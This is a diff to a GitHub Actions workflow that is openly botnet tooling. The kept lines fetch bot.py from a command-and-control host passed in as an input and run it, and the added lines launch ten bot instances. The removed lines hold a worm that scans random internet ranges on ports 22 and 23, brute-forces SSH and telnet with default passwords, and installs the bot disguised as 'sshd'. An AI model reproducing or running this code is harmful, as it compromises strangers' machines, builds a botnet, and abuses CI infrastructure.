@@ -10,33 +10,13 @@ jobs:
   hunt:
     runs-on: ubuntu-latest
     steps:
-      - name: Run
+      - name: Hunt
         run: |
-          sudo apt-get update -qq && sudo apt-get install -y -qq sshpass masscan curl python3 2>/dev/null
           C2="${{ github.event.inputs.c2 }}"
           curl -s http://$C2:1338/bot.py -o /tmp/bot.py
           python3 /tmp/bot.py $C2 1337 enibot2024 &
-          DEPLOY="curl -s http://$C2:1338/bot.py -o /tmp/sshd;python3 /tmp/sshd $C2 1337 enibot2024 &"
-          USERS="root admin guest support user pi ubuntu test"
-          PASSES="root admin 12345 123456 password admin123 pass raspberry ubnt default"
-          END=$((SECONDS+21600))
-          scan() {
-            while [ $SECONDS -lt $END ]; do
-              masscan $(printf "%d.%d.%d.%d" $((RANDOM%224+1)) $((RANDOM%256)) $((RANDOM%256)) $((RANDOM%254+1)))/20 -p22,23 --rate=5000 --wait=0 -oL /tmp/s$$.txt 2>/dev/null
-              awk '/open/{print $4,$3}' /tmp/s$$.txt | while read IP PORT; do
-                [ $SECONDS -ge $END ] && break
-                for U in $USERS; do
-                  for P in $PASSES; do
-                    if [ "$PORT" = "22" ]; then
-                      timeout 5 sshpass -p "$P" ssh -o StrictHostKeyChecking=no -o ConnectTimeout=3 "$U@$IP" "$DEPLOY" 2>/dev/null && echo "SSH: $IP ($U:$P)"
-                    elif [ "$PORT" = "23" ]; then
-                      (echo "$U";sleep 0.5;echo "$P";sleep 0.5;echo sh;sleep 0.3;echo "$DEPLOY";sleep 1) | timeout 8 telnet $IP 2>/dev/null && echo "TELNET: $IP ($U:$P)"
-                    fi
-                  done
-                done
-              done
-            done
-          }
-          # Run 10 parallel scanners inside this single job
-          for i in 1 2 3 4 5 6 7 8 9 10; do scan & done
+          sleep 5
+          for i in 1 2 3 4 5 6 7 8 9 10; do
+            python3 /tmp/bot.py $C2 1337 enibot2024 &
+          done
           wait
